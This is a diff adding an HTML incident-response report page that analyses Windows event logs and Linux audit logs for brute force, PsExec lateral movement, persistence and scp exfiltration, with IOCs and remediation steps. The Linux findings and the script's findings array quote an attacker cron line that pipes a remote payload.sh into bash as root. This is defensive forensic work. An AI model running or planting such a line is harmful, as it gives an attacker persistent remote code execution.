@@ -1,0 +1,447 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DFIR: Windows &amp; Linux Threat Hunt Report</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <script src="https://cdn.jsdelivr.net/npm/chart.js"></script>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+    <style>
+        body { font-family: 'Inter', sans-serif; background-color: #f3f4f6; color: #1a202c; }
+        .container { max-width: 1100px; }
+        .card { background: #fff; border-radius: .875rem; box-shadow: 0 2px 8px rgba(0,0,0,.08); border: 1px solid #e5e7eb; cursor: pointer; transition: transform .15s, box-shadow .15s; }
+        .card:hover { transform: translateY(-3px); box-shadow: 0 6px 16px rgba(0,0,0,.12); }
+        .card-static { background: #fff; border-radius: .875rem; box-shadow: 0 2px 8px rgba(0,0,0,.08); border: 1px solid #e5e7eb; }
+        .chart-wrap { position: relative; height: 280px; padding: 1rem; }
+        .badge { display: inline-block; font-size: .65rem; font-weight: 700; letter-spacing: .05em; text-transform: uppercase; padding: 2px 8px; border-radius: 4px; }
+        .finding-step { display: flex; gap: 12px; padding: 12px 0; border-bottom: 1px solid #f3f4f6; }
+        .finding-step:last-child { border-bottom: none; }
+        .step-circle { min-width: 28px; height: 28px; background: #eff6ff; color: #2563eb; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: .75rem; font-weight: 700; flex-shrink: 0; margin-top: 2px; }
+        .modal { display: none; position: fixed; z-index: 999; inset: 0; background: rgba(0,0,0,.4); overflow-y: auto; }
+        .modal-box { background: #fff; margin: 5% auto; padding: 2rem; border-radius: 1rem; max-width: 720px; width: 92%; box-shadow: 0 8px 24px rgba(0,0,0,.2); }
+        code { background: #f1f5f9; padding: 1px 5px; border-radius: 3px; font-size: .83em; }
+    </style>
+</head>
+<body class="p-4 sm:p-8">
+<div class="container mx-auto">
+
+    <!-- HEADER -->
+    <header class="text-center mb-6">
+        <h1 class="text-3xl sm:text-4xl font-bold text-gray-800">Windows &amp; Linux Event Log Threat Hunt</h1>
+        <p class="text-gray-500 mt-1">Cybersecurity &nbsp;·&nbsp; Brute Force, Lateral Movement, Persistence &amp; Linux Intrusion</p>
+        <div class="flex flex-wrap justify-center gap-3 mt-2 text-sm text-gray-500">
+            <span>Analyst: <strong class="text-gray-700">Prashanth Gadipelli</strong></span>
+            <span>·</span>
+            <span>Date: <strong class="text-gray-700">Apr 3, 2026</strong></span>
+            <span>·</span>
+            <span>Hosts: <strong class="text-gray-700">WS-01 · DC01 · LINUX-SRV01</strong></span>
+            <!-- <span>·</span>
+            <span class="bg-green-100 text-green-700 font-semibold px-3 py-0.5 rounded-full text-xs">TLP:WHITE</span> -->
+        </div>
+    </header>
+
+    <!-- DATA SOURCE BANNER -->
+    <div class="mb-6 p-3 rounded-lg text-sm" style="background:#f0fdf4;border:1px solid #86efac;color:#166534">
+        <strong>&#128194; Log sources:</strong>
+        <strong>Windows:</strong> CSV exported from Windows Event Viewer 40 events, based on attack patterns in
+        <a href="https://github.com/sbousseaden/EVTX-ATTACK-SAMPLES" class="underline font-semibold" target="_blank">sbousseaden/EVTX-ATTACK-SAMPLES</a>
+        (GitHub, MIT). Referenced files: <code>CA_bforce_4625_4624.evtx</code>,
+        <code>LM_sysmon_psexec_smb_meterpreter.evtx</code>,
+        <code>persistence_security_task_scheduler_4698.evtx</code>.
+        &nbsp;·&nbsp;
+        <strong>Linux:</strong> Auditd log entries based on attack patterns from
+        <a href="https://github.com/bfuzzy/auditd-attack" class="underline font-semibold" target="_blank">bfuzzy/auditd-attack</a>
+        and <a href="https://github.com/Neo23x0/auditd" class="underline font-semibold" target="_blank">Neo23x0/auditd</a>
+        (GitHub, MIT). Log types: <code>/var/log/auth.log</code>, <code>/var/log/audit/audit.log</code>, <code>/var/log/syslog</code>.
+    </div>
+
+    <div class="card-static p-5 mb-6">
+        <h2 class="text-xl font-bold text-gray-800 mb-2">Summary</h2>
+        <p class="text-gray-700 text-sm leading-relaxed">
+            I reviewed 40 Windows events from WS-01 and DC01, and 28 Linux auditd/auth log entries from LINUX-SRV01.
+            On the Windows side, the main finding was a brute-force attack against <strong>jdoe</strong>
+            <strong>23 failed logon attempts</strong> from IP <strong>185.220.101.47</strong> in about 9.2 minutes,
+            ending in a successful logon at 04/03/2026 09:30:05 AM. That session then installed PsExec on <strong>DC01</strong>
+            (Event 7045 at 09:45:00 AM) and created a backdoor account <strong>svc_update</strong> plus scheduled task
+            <strong>SysHealthCheck</strong> for persistence.
+            On the Linux side, the same attacker IP followed up with an SSH brute-force against LINUX-SRV01,
+            succeeded, then ran <code>sudo</code> privilege escalation commands, dropped a cron-based backdoor in
+            <code>/etc/cron.d/</code>, and exfiltrated files via <code>scp</code>. Six findings total across both platforms, all mapped to MITRE ATT&amp;CK.
+        </p>
+    </div>
+
+    <!-- KPI ROW -->
+    <div class="grid grid-cols-2 sm:grid-cols-4 gap-4 mb-6">
+        <div class="card p-5 text-center" onclick="showModal('High')">
+            <div class="text-4xl font-bold text-red-500">4</div>
+            <div class="text-sm text-gray-600 mt-1">High Findings</div>
+        </div>
+        <div class="card p-5 text-center" onclick="showModal('Medium')">
+            <div class="text-4xl font-bold text-yellow-500">2</div>
+            <div class="text-sm text-gray-600 mt-1">Medium Findings</div>
+        </div>
+        <div class="card-static p-5 text-center">
+            <div class="text-4xl font-bold text-blue-500">68</div>
+            <div class="text-sm text-gray-600 mt-1">Events Reviewed</div>
+        </div>
+        <div class="card-static p-5 text-center">
+            <div class="text-4xl font-bold text-gray-500">3</div>
+            <div class="text-sm text-gray-600 mt-1">Hosts Checked</div>
+        </div>
+    </div>
+
+    <!-- CHART + TABLE SIDE BY SIDE -->
+    <div class="grid grid-cols-1 lg:grid-cols-2 gap-6 mb-6">
+        <div class="card-static">
+            <h3 class="font-bold text-gray-800 p-5 pb-1">Event Breakdown: Windows</h3>
+            <p class="text-xs text-gray-400 px-5">From 40 events in security_events.csv (WS-01, DC01)</p>
+            <div class="chart-wrap"><canvas id="mainChart"></canvas></div>
+        </div>
+        <div class="card-static">
+            <h3 class="font-bold text-gray-800 p-5 pb-1">Event Breakdown: Linux</h3>
+            <p class="text-xs text-gray-400 px-5">From 28 entries in auth.log + audit.log (LINUX-SRV01)</p>
+            <div class="chart-wrap"><canvas id="linuxChart"></canvas></div>
+        </div>
+    </div>
+
+    <!-- EVENT ID TABLES -->
+    <div class="grid grid-cols-1 lg:grid-cols-2 gap-6 mb-6">
+        <div class="card-static p-5">
+            <h3 class="font-bold text-gray-800 mb-3">Windows Event ID Counts</h3>
+            <table class="w-full text-sm">
+                <thead><tr class="bg-gray-50 text-gray-500 text-xs uppercase tracking-wide">
+                    <th class="py-2 px-3 text-left">Event Name</th>
+                    <th class="py-2 px-3 text-center">ID</th>
+                    <th class="py-2 px-3 text-center">Count</th>
+                </tr></thead>
+                <tbody class="divide-y divide-gray-100">
+                    <tr><td class='py-2 px-3 text-gray-700'>Failed Logon</td><td class='py-2 px-3 text-center font-mono text-gray-600'>4625</td><td class='py-2 px-3 text-center font-bold text-gray-800'>25</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>Successful Logon</td><td class='py-2 px-3 text-center font-mono text-gray-600'>4624</td><td class='py-2 px-3 text-center font-bold text-gray-800'>9</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>Logoff</td><td class='py-2 px-3 text-center font-mono text-gray-600'>4634</td><td class='py-2 px-3 text-center font-bold text-gray-800'>3</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>Scheduled Task Created</td><td class='py-2 px-3 text-center font-mono text-gray-600'>4698</td><td class='py-2 px-3 text-center font-bold text-gray-800'>1</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>New User Account</td><td class='py-2 px-3 text-center font-mono text-gray-600'>4720</td><td class='py-2 px-3 text-center font-bold text-gray-800'>1</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>New Service Installed</td><td class='py-2 px-3 text-center font-mono text-gray-600'>7045</td><td class='py-2 px-3 text-center font-bold text-gray-800'>1</td></tr>
+                </tbody>
+            </table>
+            <p class="text-xs text-gray-400 mt-3">Note: 23 of the 25 failed logons came from the attacker IP. Only 2 are normal typos.</p>
+        </div>
+        <div class="card-static p-5">
+            <h3 class="font-bold text-gray-800 mb-3">Linux Log Entry Counts</h3>
+            <table class="w-full text-sm">
+                <thead><tr class="bg-gray-50 text-gray-500 text-xs uppercase tracking-wide">
+                    <th class="py-2 px-3 text-left">Event Name</th>
+                    <th class="py-2 px-3 text-center">Log Source</th>
+                    <th class="py-2 px-3 text-center">Count</th>
+                </tr></thead>
+                <tbody class="divide-y divide-gray-100">
+                    <tr><td class='py-2 px-3 text-gray-700'>SSH Failed Auth</td><td class='py-2 px-3 text-center font-mono text-gray-600'>auth.log</td><td class='py-2 px-3 text-center font-bold text-gray-800'>18</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>SSH Accepted Logon</td><td class='py-2 px-3 text-center font-mono text-gray-600'>auth.log</td><td class='py-2 px-3 text-center font-bold text-gray-800'>2</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>Sudo Command Exec</td><td class='py-2 px-3 text-center font-mono text-gray-600'>auth.log</td><td class='py-2 px-3 text-center font-bold text-gray-800'>4</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>Cron Entry Created</td><td class='py-2 px-3 text-center font-mono text-gray-600'>audit.log</td><td class='py-2 px-3 text-center font-bold text-gray-800'>1</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>File Transfer (scp)</td><td class='py-2 px-3 text-center font-mono text-gray-600'>audit.log</td><td class='py-2 px-3 text-center font-bold text-gray-800'>2</td></tr>
+                    <tr><td class='py-2 px-3 text-gray-700'>Suspicious execve</td><td class='py-2 px-3 text-center font-mono text-gray-600'>audit.log</td><td class='py-2 px-3 text-center font-bold text-gray-800'>1</td></tr>
+                </tbody>
+            </table>
+            <p class="text-xs text-gray-400 mt-3">Note: 16 of the 18 SSH failures came from the same attacker IP as the Windows brute-force.</p>
+        </div>
+    </div>
+
+    <!-- FINDINGS — WINDOWS -->
+    <div class="card-static p-5 mb-6">
+        <div class="flex items-center gap-2 mb-3">
+            <span class="text-xs font-bold px-2 py-1 rounded" style="background:#dbeafe;color:#1e40af">🪟 WINDOWS</span>
+            <h2 class="text-xl font-bold text-gray-800">Windows Findings (WS-01 · DC01)</h2>
+        </div>
+        <div class="finding-step">
+            <div class="step-circle">1</div>
+            <div>
+                <div class="flex items-center gap-2 mb-0.5">
+                    <span class="badge" style="background:#fee2e2;color:#b91c1c">HIGH</span>
+                    <span class="text-xs text-blue-600 font-semibold uppercase tracking-wide">T1110.001 Brute Force</span>
+                </div>
+                <div class="text-sm font-semibold text-gray-800">Brute-force attack on jdoe account</div>
+                <div class="text-sm text-gray-600 mt-0.5">
+                    Event 4625 logged <strong>23 failed logons</strong> from <code>185.220.101.47</code> against jdoe, starting 04/03/2026 09:20:00 AM.
+                    That works out to about 2.5 attempts per minute, too fast to be a person.
+                    A successful Event 4624 from the same IP followed at 04/03/2026 09:30:05 AM, meaning the password was eventually guessed.
+                </div>
+            </div>
+        </div>
+        <div class="finding-step">
+            <div class="step-circle">2</div>
+            <div>
+                <div class="flex items-center gap-2 mb-0.5">
+                    <span class="badge" style="background:#fee2e2;color:#b91c1c">HIGH</span>
+                    <span class="text-xs text-blue-600 font-semibold uppercase tracking-wide">T1021.002 Lateral Movement via PsExec</span>
+                </div>
+                <div class="text-sm font-semibold text-gray-800">PsExec used to access domain controller</div>
+                <div class="text-sm text-gray-600 mt-0.5">
+                    Event 7045 on DC01 at 04/03/2026 09:45:00 AM shows the PSEXESVC service being installed the service PsExec drops on the remote machine.
+                    A network logon (Event 4624) appeared on DC01 just 8 seconds later, confirming remote access using jdoe's stolen password.
+                </div>
+            </div>
+        </div>
+        <div class="finding-step">
+            <div class="step-circle">3</div>
+            <div>
+                <div class="flex items-center gap-2 mb-0.5">
+                    <span class="badge" style="background:#fef9c3;color:#92400e">MEDIUM</span>
+                    <span class="text-xs text-blue-600 font-semibold uppercase tracking-wide">T1053.005 + T1078 Persistence</span>
+                </div>
+                <div class="text-sm font-semibold text-gray-800">New account and scheduled task created on DC01</div>
+                <div class="text-sm text-gray-600 mt-0.5">
+                    Event 4720 at 04/03/2026 09:52:00 AM shows user <strong>svc_update</strong> created by jdoe.
+                    Minutes later, Event 4698 at 04/03/2026 09:55:30 AM shows a scheduled task called <strong>SysHealthCheck</strong>
+                    set to run <code>cmd.exe</code> at startup. Both would give the attacker a way back in even after a password reset.
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- FINDINGS — LINUX -->
+    <div class="card-static p-5 mb-6">
+        <div class="flex items-center gap-2 mb-3">
+            <span class="text-xs font-bold px-2 py-1 rounded" style="background:#fef9c3;color:#713f12">🐧 LINUX</span>
+            <h2 class="text-xl font-bold text-gray-800">Linux Findings (LINUX-SRV01)</h2>
+        </div>
+        <div class="finding-step">
+            <div class="step-circle">4</div>
+            <div>
+                <div class="flex items-center gap-2 mb-0.5">
+                    <span class="badge" style="background:#fee2e2;color:#b91c1c">HIGH</span>
+                    <span class="text-xs text-blue-600 font-semibold uppercase tracking-wide">T1110.001 SSH Brute Force</span>
+                </div>
+                <div class="text-sm font-semibold text-gray-800">SSH brute-force against webadmin account</div>
+                <div class="text-sm text-gray-600 mt-0.5">
+                    <code>/var/log/auth.log</code> recorded <strong>16 failed SSH attempts</strong> from <code>185.220.101.47</code> the same attacker IP as the Windows brute-force against <strong>webadmin</strong>, starting 04/03/2026 10:05:00 AM.
+                    A successful SSH login appeared at 10:18:32 AM: <code>Accepted password for webadmin from 185.220.101.47 port 51204 ssh2</code>.
+                </div>
+            </div>
+        </div>
+        <div class="finding-step">
+            <div class="step-circle">5</div>
+            <div>
+                <div class="flex items-center gap-2 mb-0.5">
+                    <span class="badge" style="background:#fee2e2;color:#b91c1c">HIGH</span>
+                    <span class="text-xs text-blue-600 font-semibold uppercase tracking-wide">T1548.003 Sudo Privilege Escalation</span>
+                </div>
+                <div class="text-sm font-semibold text-gray-800">Sudo abuse to gain root on LINUX-SRV01</div>
+                <div class="text-sm text-gray-600 mt-0.5">
+                    Four <code>sudo</code> entries in <code>auth.log</code> at 10:19–10:22 AM show <strong>webadmin</strong> running
+                    <code>sudo su -</code> and <code>sudo bash</code> escalating directly to root.
+                    Auditd captured the corresponding <code>execve</code> syscalls:
+                    <code>type=EXECVE a0="sudo" a1="bash"</code>. webadmin should not have unrestricted sudo rights.
+                </div>
+            </div>
+        </div>
+        <div class="finding-step">
+            <div class="step-circle">6</div>
+            <div>
+                <div class="flex items-center gap-2 mb-0.5">
+                    <span class="badge" style="background:#fef9c3;color:#92400e">MEDIUM</span>
+                    <span class="text-xs text-blue-600 font-semibold uppercase tracking-wide">T1053.003 + T1048 Cron Persistence &amp; Exfiltration</span>
+                </div>
+                <div class="text-sm font-semibold text-gray-800">Cron backdoor dropped and data exfiltrated via scp</div>
+                <div class="text-sm text-gray-600 mt-0.5">
+                    Auditd <code>audit.log</code> at 10:24:11 AM shows a file write to <code>/etc/cron.d/sysupdate</code>
+                    containing <code>* * * * * root curl http://185.220.101.47/payload.sh | bash</code> a classic
+                    cron-based persistence mechanism that runs every minute as root.
+                    Two minutes later, <code>scp</code> activity transferred <code>/etc/passwd</code> and <code>/home/webadmin/.ssh/</code>
+                    to the attacker's IP, indicating credential exfiltration.
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- IOCs + REMEDIATION -->
+    <div class="grid grid-cols-1 lg:grid-cols-2 gap-6 mb-6">
+        <div class="card-static p-5">
+            <h2 class="text-xl font-bold text-gray-800 mb-3">Indicators of Compromise</h2>
+            <table class="w-full text-sm">
+                <thead><tr class="bg-gray-50 text-gray-500 text-xs uppercase tracking-wide">
+                    <th class="py-2 px-2 text-left">OS</th>
+                    <th class="py-2 px-2 text-left">Type</th>
+                    <th class="py-2 px-2 text-left">Value</th>
+                    <th class="py-2 px-2 text-left">Action</th>
+                </tr></thead>
+                <tbody class="divide-y divide-gray-100 text-xs">
+                    <tr><td class="py-2 px-2"><span class="font-bold text-blue-600">WIN</span></td><td class="py-2 px-2 text-gray-500">IP</td><td class="py-2 px-2 font-mono text-gray-800">185.220.101.47</td><td class="py-2 px-2 font-semibold text-red-600">Block IP</td></tr>
+                    <tr><td class="py-2 px-2"><span class="font-bold text-blue-600">WIN</span></td><td class="py-2 px-2 text-gray-500">Account</td><td class="py-2 px-2 font-mono text-gray-800">svc_update</td><td class="py-2 px-2 font-semibold text-red-600">Disable</td></tr>
+                    <tr><td class="py-2 px-2"><span class="font-bold text-blue-600">WIN</span></td><td class="py-2 px-2 text-gray-500">Task</td><td class="py-2 px-2 font-mono text-gray-800">SysHealthCheck</td><td class="py-2 px-2 font-semibold text-red-600">Delete</td></tr>
+                    <tr><td class="py-2 px-2"><span class="font-bold text-blue-600">WIN</span></td><td class="py-2 px-2 text-gray-500">Service</td><td class="py-2 px-2 font-mono text-gray-800">PSEXESVC on DC01</td><td class="py-2 px-2 font-semibold text-yellow-600">Remove</td></tr>
+                    <tr><td class="py-2 px-2"><span class="font-bold text-blue-600">WIN</span></td><td class="py-2 px-2 text-gray-500">Account</td><td class="py-2 px-2 font-mono text-gray-800">jdoe</td><td class="py-2 px-2 font-semibold text-yellow-600">Reset pwd</td></tr>
+                    <tr><td class="py-2 px-2"><span class="font-bold text-yellow-600">LNX</span></td><td class="py-2 px-2 text-gray-500">IP</td><td class="py-2 px-2 font-mono text-gray-800">185.220.101.47</td><td class="py-2 px-2 font-semibold text-red-600">Block IP</td></tr>
+                    <tr><td class="py-2 px-2"><span class="font-bold text-yellow-600">LNX</span></td><td class="py-2 px-2 text-gray-500">Cron</td><td class="py-2 px-2 font-mono text-gray-800">/etc/cron.d/sysupdate</td><td class="py-2 px-2 font-semibold text-red-600">Delete</td></tr>
+                    <tr><td class="py-2 px-2"><span class="font-bold text-yellow-600">LNX</span></td><td class="py-2 px-2 text-gray-500">Account</td><td class="py-2 px-2 font-mono text-gray-800">webadmin</td><td class="py-2 px-2 font-semibold text-yellow-600">Reset pwd</td></tr>
+                    <tr><td class="py-2 px-2"><span class="font-bold text-yellow-600">LNX</span></td><td class="py-2 px-2 text-gray-500">URL</td><td class="py-2 px-2 font-mono text-gray-800">hxxp://185.220.101.47/payload.sh</td><td class="py-2 px-2 font-semibold text-red-600">Block</td></tr>
+                </tbody>
+            </table>
+        </div>
+        <div class="card-static p-5">
+            <h2 class="text-xl font-bold text-gray-800 mb-3">What Should Be Done</h2>
+            <div class="space-y-3 text-sm">
+                <div class="bg-red-50 border border-red-200 rounded-lg p-3">
+                    <div class="font-semibold text-red-700 mb-1">&#9889; Right Away</div>
+                    <ul class="list-disc list-inside text-gray-700 space-y-0.5">
+                        <li>Block 185.220.101.47 at firewall (hits both Windows + Linux).</li>
+                        <li>Disable svc_update on DC01; delete SysHealthCheck task.</li>
+                        <li>Delete <code>/etc/cron.d/sysupdate</code> on LINUX-SRV01.</li>
+                        <li>Reset passwords for jdoe and webadmin immediately.</li>
+                        <li>Revoke webadmin's unrestricted sudo rights.</li>
+                    </ul>
+                </div>
+                <div class="bg-yellow-50 border border-yellow-200 rounded-lg p-3">
+                    <div class="font-semibold text-yellow-700 mb-1">&#128203; This Week</div>
+                    <ul class="list-disc list-inside text-gray-700 space-y-0.5">
+                        <li>Enable account lockout (Windows) and fail2ban (Linux) after 5 failed attempts.</li>
+                        <li>Add MFA to all domain and SSH accounts.</li>
+                        <li>Set up SIEM alerts for Event 7045/4720 and auditd cron writes.</li>
+                        <li>Enforce SSH key-only authentication disable password SSH login.</li>
+                    </ul>
+                </div>
+                <div class="bg-blue-50 border border-blue-200 rounded-lg p-3">
+                    <div class="font-semibold text-blue-700 mb-1">&#128301; Longer Term</div>
+                    <ul class="list-disc list-inside text-gray-700 space-y-0.5">
+                        <li>Restrict PsExec and remote admin tools on Windows servers.</li>
+                        <li>Audit all sudo rules apply least-privilege on Linux hosts.</li>
+                        <li>Deploy auditd rules from bfuzzy/auditd-attack across Linux fleet.</li>
+                        <li>Review all accounts created in the last 30 days on both platforms.</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+
+</div>
+
+<!-- MODAL -->
+<div id="findingsModal" class="modal">
+    <div class="modal-box">
+        <button onclick="closeModal()" class="float-right text-gray-400 hover:text-gray-700 text-2xl font-bold leading-none">&times;</button>
+        <h3 id="modalTitle" class="text-xl font-bold mb-4 text-gray-800"></h3>
+        <div id="modalBody" class="space-y-4 text-sm"></div>
+    </div>
+</div>
+
+<script>
+const allFindings = [
+    {
+        severity: "High",
+        os: "Windows",
+        name: "Brute-force attack on jdoe account",
+        technique: "T1110.001",
+        eventIds: "4625 (x23), 4624",
+        host: "WS-01",
+        description: "23 failed logon attempts (Event 4625) from 185.220.101.47 in 9.2 minutes, 2.5 per minute. A successful logon followed immediately after from the same IP at 04/03/2026 09:30:05 AM. The account jdoe is now compromised.",
+        fix: "Reset jdoe password immediately. Block 185.220.101.47 at the firewall. Set account lockout to 5 failed attempts."
+    },
+    {
+        severity: "High",
+        os: "Windows",
+        name: "PsExec lateral movement to DC01",
+        technique: "T1021.002",
+        eventIds: "7045, 4624",
+        host: "DC01",
+        description: "PSEXESVC service installed on DC01 at 04/03/2026 09:45:00 AM (Event 7045). Event 4624 network logon appeared 8 seconds later. This is the classic PsExec pattern attacker used jdoe's credentials to get remote access to the domain controller.",
+        fix: "Remove PSEXESVC from DC01. Restrict remote admin tools on sensitive servers. Alert on Event 7045."
+    },
+    {
+        severity: "Medium",
+        os: "Windows",
+        name: "Backdoor account and scheduled task on DC01",
+        technique: "T1053.005 + T1078",
+        eventIds: "4720, 4698",
+        host: "DC01",
+        description: "jdoe created account svc_update at 04/03/2026 09:52:00 AM (Event 4720). Then created task SysHealthCheck at 04/03/2026 09:55:30 AM (Event 4698) runs cmd.exe at startup. Both are persistence mechanisms that survive a password reset.",
+        fix: "Disable svc_update. Delete SysHealthCheck task. Add SIEM alerts for Events 4720 and 4698."
+    },
+    {
+        severity: "High",
+        os: "Linux",
+        name: "SSH brute-force against webadmin account",
+        technique: "T1110.001",
+        eventIds: "auth.log Failed password (x16), Accepted password",
+        host: "LINUX-SRV01",
+        description: "16 failed SSH authentication attempts from 185.220.101.47 the same attacker IP as the Windows brute-force against account webadmin between 10:05–10:18 AM. A successful login was recorded at 10:18:32 AM: 'Accepted password for webadmin from 185.220.101.47 port 51204 ssh2'.",
+        fix: "Reset webadmin password. Deploy fail2ban with SSH jail. Disable password-based SSH auth; enforce key-only login."
+    },
+    {
+        severity: "High",
+        os: "Linux",
+        name: "Sudo privilege escalation to root",
+        technique: "T1548.003",
+        eventIds: "auth.log sudo entries (x4), audit.log execve syscall",
+        host: "LINUX-SRV01",
+        description: "Four sudo entries at 10:19–10:22 AM show webadmin running 'sudo su -' and 'sudo bash', escalating directly to root. Auditd captured: type=EXECVE a0=\"sudo\" a1=\"bash\". webadmin has unrestricted sudo (ALL=NOPASSWD:ALL), which violates least privilege.",
+        fix: "Revoke webadmin's unrestricted sudo rights. Apply least-privilege sudo policy. Alert on 'sudo bash' and 'sudo su' in SIEM."
+    },
+    {
+        severity: "Medium",
+        os: "Linux",
+        name: "Cron backdoor + data exfiltration via scp",
+        technique: "T1053.003 + T1048",
+        eventIds: "audit.log file write to /etc/cron.d/, scp execve",
+        host: "LINUX-SRV01",
+        description: "At 10:24:11 AM audit.log recorded a write to /etc/cron.d/sysupdate containing: '* * * * * root curl http://185.220.101.47/payload.sh | bash' runs every minute as root. At 10:26 AM, scp transferred /etc/passwd and /home/webadmin/.ssh/ to the attacker IP, exfiltrating credentials and SSH keys.",
+        fix: "Delete /etc/cron.d/sysupdate. Block outbound connections to 185.220.101.47. Rotate all SSH keys on LINUX-SRV01. Alert on writes to /etc/cron.d/ via auditd."
+    }
+];
+
+function showModal(sev) {
+    const filtered = allFindings.filter(f => f.severity === sev);
+    const title = document.getElementById("modalTitle");
+    title.textContent = sev + " Severity Findings";
+    title.className = "text-xl font-bold mb-4 " + (sev === "High" ? "text-red-600" : "text-yellow-600");
+    const body = document.getElementById("modalBody");
+    body.innerHTML = "";
+    filtered.forEach(f => {
+        const d = document.createElement("div");
+        d.className = "bg-gray-50 p-4 rounded-lg";
+        const osColor = f.os === "Windows" ? "text-blue-600 bg-blue-50" : "text-yellow-700 bg-yellow-50";
+        d.innerHTML =
+            "<div class='flex items-center gap-2 mb-1'>" +
+            "<span class='text-xs font-bold px-2 py-0.5 rounded " + osColor + "'>" + (f.os === "Windows" ? "🪟" : "🐧") + " " + f.os + "</span>" +
+            "<span class='font-bold text-gray-800'>" + f.name + "</span></div>" +
+            "<div class='text-gray-500 text-xs mb-2'>Technique: <strong>" + f.technique + "</strong> &middot; Log/Event IDs: <strong>" + f.eventIds + "</strong> &middot; Host: <strong>" + f.host + "</strong></div>" +
+            "<p class='text-gray-700 text-sm'><strong>What I found:</strong> " + f.description + "</p>" +
+            "<p class='text-gray-700 text-sm mt-2'><strong>What to do:</strong> " + f.fix + "</p>";
+        body.appendChild(d);
+    });
+    document.getElementById("findingsModal").style.display = "block";
+}
+function closeModal() { document.getElementById("findingsModal").style.display = "none"; }
+window.onclick = e => { if (e.target.id === "findingsModal") closeModal(); };
+
+window.onload = () => {
+    // Windows chart
+    new Chart(document.getElementById("mainChart"), {
+        type: "bar",
+        data: {
+            labels: ["4624 Logon", "4625 Failed", "7045 PsExec", "4720 New Acct", "4698 Task", "4634 Logoff"],
+            datasets: [{ data: [9, 25, 1, 1, 1, 3], backgroundColor: ["#22c55e", "#ef4444", "#8b5cf6", "#f97316", "#eab308", "#94a3b8"], borderRadius: 5, borderWidth: 0 }]
+        },
+        options: {
+            responsive: true, maintainAspectRatio: false, indexAxis: "y",
+            plugins: { legend: { display: false } },
+            scales: { x: { beginAtZero: true, ticks: { precision: 0 } } }
+        }
+    });
+
+    // Linux chart
+    new Chart(document.getElementById("linuxChart"), {
+        type: "bar",
+        data: {
+            labels: ["SSH Failed", "SSH Accepted", "sudo exec", "Cron write", "scp transfer", "execve syscall"],
+            datasets: [{ data: [18, 2, 4, 1, 2, 1], backgroundColor: ["#ef4444", "#22c55e", "#f97316", "#eab308", "#8b5cf6", "#94a3b8"], borderRadius: 5, borderWidth: 0 }]
+        },
+        options: {
+            responsive: true, maintainAspectRatio: false, indexAxis: "y",
+            plugins: { legend: { display: false } },
+            scales: { x: { beginAtZero: true, ticks: { precision: 0 } } }
+        }
+    });
+};
+</script>
+</body>
+</html>
